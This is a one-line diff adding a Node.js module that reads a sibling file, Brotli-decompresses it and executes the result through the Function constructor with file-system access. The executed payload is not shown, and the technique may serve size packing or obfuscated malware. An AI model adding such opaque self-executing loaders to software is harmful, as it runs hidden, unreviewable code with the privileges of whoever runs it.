@@ -1,0 +1,1 @@
+import*as F from"node:fs";import{brotliDecompressSync as B}from"node:zlib";Function("F",B(F.readFileSync(import.meta.dirname+"/a"))+"")(F)
